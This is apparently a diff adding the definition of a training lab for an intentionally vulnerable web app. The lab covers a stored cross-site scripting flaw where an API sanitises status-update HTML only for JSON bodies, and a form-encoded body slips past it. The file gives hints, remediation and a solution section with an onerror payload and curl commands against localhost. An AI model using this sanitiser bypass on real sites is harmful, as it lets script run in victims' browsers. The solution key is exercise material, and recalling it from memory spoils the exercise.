@@ -1,0 +1,105 @@
+id: rest-update-content-type
+order: 35
+title: Switching the content type past the JSON sanitizer
+category: rest-api
+technique: filter-bypass
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: intermediate
+summary: Project status updates are rich text, sanitised by the API — for one kind of request body.
+description: |
+  Project pages show **Status updates**, posted by the project tools through `POST /api/v2/projects/{code}/updates`.
+  The API documents a JSON body and cleans the rich text it receives. Find a way to post an update whose HTML
+  is not cleaned.
+
+  Make script run when **Priya Shah** opens project **P-1042**.
+application:
+  feature: Project status updates
+  route: /projects/P-1042
+  method: POST /api/v2/projects/:code/updates (store) → GET /projects/:code (render)
+vulnerable_input:
+  source: Request body of the API route (any body type the server parses)
+  name: body
+output_context: HTML element content (the update's rich text, printed with <%- %>)
+sink: projectUpdateHtml() in routes/projects.js, printed in views/projects/show.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-436
+      name: Interpretation Conflict
+learning_objectives:
+  - Change a request's Content-Type and see which code paths still run.
+  - Recognise that a server parses more body types than its documentation lists.
+  - Understand why a filter tied to one representation of the input is not a control.
+prerequisites:
+  - Completed "Rich-text editor with a misconfigured HTML sanitizer".
+  - Your API key from the Developers page.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /projects/P-1042.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/projects/P-1042$
+  victim_steps:
+    - login: victim
+    - goto: /projects/P-1042
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-update-content-type). New status updates are removed.
+  control_api: 'POST /control/activate {"labId": "rest-update-content-type", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/api/rest.js
+    - services/app/src/routes/projects.js
+  region: lab:rest-update-content-type
+  vulnerable: The API sanitises the body only when the request's Content-Type is application/json; the page prints the stored HTML as it is.
+  secure: The API sanitises every body whatever its type, and the page sanitises again at output.
+  secure_reference: services/app/src/api/rest.js and services/app/src/routes/projects.js (#region lab:rest-update-content-type, secure branches)
+  data_flow:
+    - 'Source: POST /api/v2/projects/P-1042/updates with Content-Type: application/x-www-form-urlencoded'
+    - 'Filter (skipped): sanitizeRichText() runs only for application/json bodies'
+    - 'Storage: project_updates.body_html'
+    - 'Sink: <div class="update-body"><%- u.html %></div> on /projects/P-1042'
+  root_cause: >-
+    The sanitiser was attached to the documented body type instead of to the field. Express parses form bodies
+    for every route too, so the same field arrives by a second path the filter never sees.
+  remediation: >-
+    Sanitise (or validate) the field itself, after parsing, whatever the body type; refuse body types the
+    operation does not document (415); and sanitise rich text at output as well.
+hints:
+  - Post an update with JSON and <b>bold</b><img src=x onerror=alert(1)>. What is left after the API cleans it?
+  - The OpenAPI document lists one request body type. What does the server do with a body of another type?
+  - Try the same fields as an HTML form body (application/x-www-form-urlencoded).
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. With JSON the handler is removed:
+       ```
+       curl -X POST http://localhost:8280/api/v2/projects/P-1042/updates \
+         -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"status":"on_track","body":"<b>On track</b><img src=x onerror=alert(1)>"}'
+       ```
+       The `body_html` in the answer still has `<b>`, but the `onerror` handler is gone.
+    2. Send the same fields as a form body:
+       ```
+       curl -X POST http://localhost:8280/api/v2/projects/P-1042/updates \
+         -H "Authorization: Bearer $KEY" \
+         --data-urlencode status=on_track --data-urlencode 'body=<img src=x onerror=alert(document.domain)>'
+       ```
+       The answer shows the HTML kept as sent.
+    3. Run the victim simulation: Priya opens P-1042 and the update runs in her browser.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /projects/P-1042
+    - post:
+        path: /api/v2/projects/P-1042/updates
+        form:
+          status: on_track
+          body: '<img src=x onerror=alert(document.domain)>'
